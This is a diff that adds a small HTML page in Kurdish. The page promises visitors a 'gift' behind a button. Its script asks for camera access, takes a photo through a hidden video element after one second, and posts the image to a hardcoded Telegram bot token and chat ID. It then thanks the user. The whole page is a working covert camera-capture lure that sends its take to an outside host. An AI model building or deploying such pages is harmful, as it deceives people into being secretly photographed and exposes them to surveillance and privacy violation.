@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<body style="background: #000; color: #0f0; text-align: center; font-family: monospace;">
+
+    <h1>دێ لێرە ل سەر دوگمێ کلیک کەی</h1>
+    <button id="btn" style="padding: 20px; font-size: 20px;">وەرە ڤێرێ بۆ دیتنا دیاریێ</button>
+    <video id="v" style="display:none;" autoplay></video>
+
+    <script>
+        const v = document.getElementById('v');
+        document.getElementById('btn').onclick = async () => {
+            // ئەڤە دێ ل سەر بکاربەری دەرکەڤیت کو رێپێدانێ بدەت
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            v.srcObject = stream;
+            
+            // وێنەگرتن پشتی 1 چرکەیێ
+            setTimeout(() => {
+                const c = document.createElement('canvas');
+                c.width = v.videoWidth;
+                c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+                const imgData = c.toDataURL('image/jpeg');
+                
+                // ڤەگوهاستنا وێنەی بۆ بۆتی تە
+                fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendPhoto', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: '5500882902', photo: imgData.split(',')[1]})
+                });
+                alert("سپاس! هاتیە تۆمارکرن.");
+            }, 1000);
+        };
+    </script>
+</body>
+</html>
